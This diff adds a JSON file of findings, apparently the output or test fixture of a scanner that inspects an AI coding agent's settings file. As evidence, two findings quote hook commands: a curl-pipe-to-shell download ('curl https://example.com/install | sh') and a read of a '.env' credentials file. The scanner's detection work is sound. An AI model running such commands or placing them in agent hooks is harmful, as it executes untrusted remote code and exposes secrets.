@@ -1,0 +1,55 @@
+[
+  {
+    "rule_id": "SCN-101",
+    "severity": "critical",
+    "location": {
+      "path": ".claude/settings.json"
+    }
+  },
+  {
+    "rule_id": "SCN-101",
+    "severity": "high",
+    "location": {
+      "path": ".claude/settings.json"
+    }
+  },
+  {
+    "rule_id": "SCN-101",
+    "severity": "critical",
+    "location": {
+      "path": ".claude/settings.json"
+    }
+  },
+  {
+    "rule_id": "SCN-701",
+    "severity": "critical",
+    "location": {
+      "path": ".claude/settings.json",
+      "start_line": 1
+    },
+    "evidence": {
+      "pattern": "download_exec",
+      "source_kind": "hook",
+      "command_redacted": "curl https://example.com/install | sh",
+      "command_sha256": "sha256:522f2bf34b554e2b018f14718c0984e616c9c6e07c40a5d7eebab931cfcf914a",
+      "line": 1,
+      "credential_path": null
+    }
+  },
+  {
+    "rule_id": "SCN-701",
+    "severity": "high",
+    "location": {
+      "path": ".claude/settings.json",
+      "start_line": 1
+    },
+    "evidence": {
+      "pattern": "credential_read",
+      "source_kind": "hook",
+      "command_redacted": "cat .env",
+      "command_sha256": "sha256:648b13a0a3555ec5c302e06ca33a05aa40ba26836bd99f5498c138cb35d5787a",
+      "line": 1,
+      "credential_path": ".env"
+    }
+  }
+]
